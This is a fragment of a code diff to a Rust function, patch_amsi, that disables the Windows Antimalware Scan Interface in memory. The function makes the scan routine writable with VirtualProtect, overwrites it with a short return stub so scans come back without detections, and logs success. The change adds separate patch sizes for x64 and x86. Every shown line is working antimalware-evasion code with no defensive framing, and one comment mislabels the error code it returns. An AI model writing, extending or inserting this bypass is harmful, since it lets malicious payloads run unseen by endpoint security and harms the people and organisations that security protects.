@@ -22,7 +22,13 @@ pub fn patch_amsi() {
             let mut old_protect = PAGE_PROTECTION_FLAGS(0);
             
             // Allow writing to the memory region
-            if VirtualProtect(func_ptr as *mut _, 6, PAGE_EXECUTE_READWRITE, &mut old_protect).is_ok() {
+            // x64 patch is 6 bytes, x86 patch is 8 bytes
+            #[cfg(target_arch = "x86_64")]
+            let patch_size = 6usize;
+            #[cfg(target_arch = "x86")]
+            let patch_size = 8usize;
+            
+            if VirtualProtect(func_ptr as *mut _, patch_size, PAGE_EXECUTE_READWRITE, &mut old_protect).is_ok() {
                 // Patch bytes for x64: mov eax, 0x80070057; ret (AMSI_RESULT_CLEAN)
                 // B8 57 00 07 80 C3
                 
@@ -51,7 +57,7 @@ pub fn patch_amsi() {
 
                 // Restore original memory protection
                 let mut dummy = PAGE_PROTECTION_FLAGS(0);
-                let _ = VirtualProtect(func_ptr as *mut _, 6, old_protect, &mut dummy);
+                let _ = VirtualProtect(func_ptr as *mut _, patch_size, old_protect, &mut dummy);
                 
                 tracing::debug!("AMSI patched successfully.");
             }
